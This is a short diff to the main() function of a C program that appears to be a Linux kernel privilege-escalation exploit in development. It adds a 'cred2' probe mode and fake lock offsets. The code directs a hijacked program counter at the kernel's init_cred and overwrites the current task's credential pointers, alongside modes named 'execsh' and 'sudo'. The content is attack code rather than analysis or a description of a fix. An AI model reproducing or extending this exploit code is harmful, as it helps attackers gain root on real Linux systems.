@@ -1398,6 +1398,7 @@ int main(int argc, char **argv)
     else if (argc > 1 && !strcmp(argv[1], "realcred")) g_probe = 18;
     else if (argc > 1 && !strcmp(argv[1], "spinonly")) g_probe = 19;
     else if (argc > 1 && !strcmp(argv[1], "credcheck")) g_probe = 7;
+    else if (argc > 1 && !strcmp(argv[1], "cred2")) g_probe = 97;
     else if (argc > 1 && !strcmp(argv[1], "ladder")) g_probe = 22;
     else if (argc > 1 && !strcmp(argv[1], "execsh")) g_probe = 23;
     else if (argc > 1 && !strcmp(argv[1], "sudo")) g_probe = 24;
@@ -1763,7 +1764,10 @@ int main(int argc, char **argv)
                  g_lock = g_task + TASK_PI_WAITERS; break;
         /* real_cred first: tells us whether the two cred pointers disagreeing
          * is what breaks, or the value itself */
-        case 18: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + 0x7e0;     break;
+        case 18: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + 0x7e0;
+                 g_lock = g_task + MUNCH_FAKE_LOCK1_OFF; break;
+        case 97: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;
+                 g_lock = g_task + MUNCH_FAKE_LOCK2_OFF; break;
         case 19: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;  break;
         case 22: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;  break;
         case 23: g_pc = g_text + OFF_INIT_CRED;        g_right = g_cur + TASK_CRED;  break;
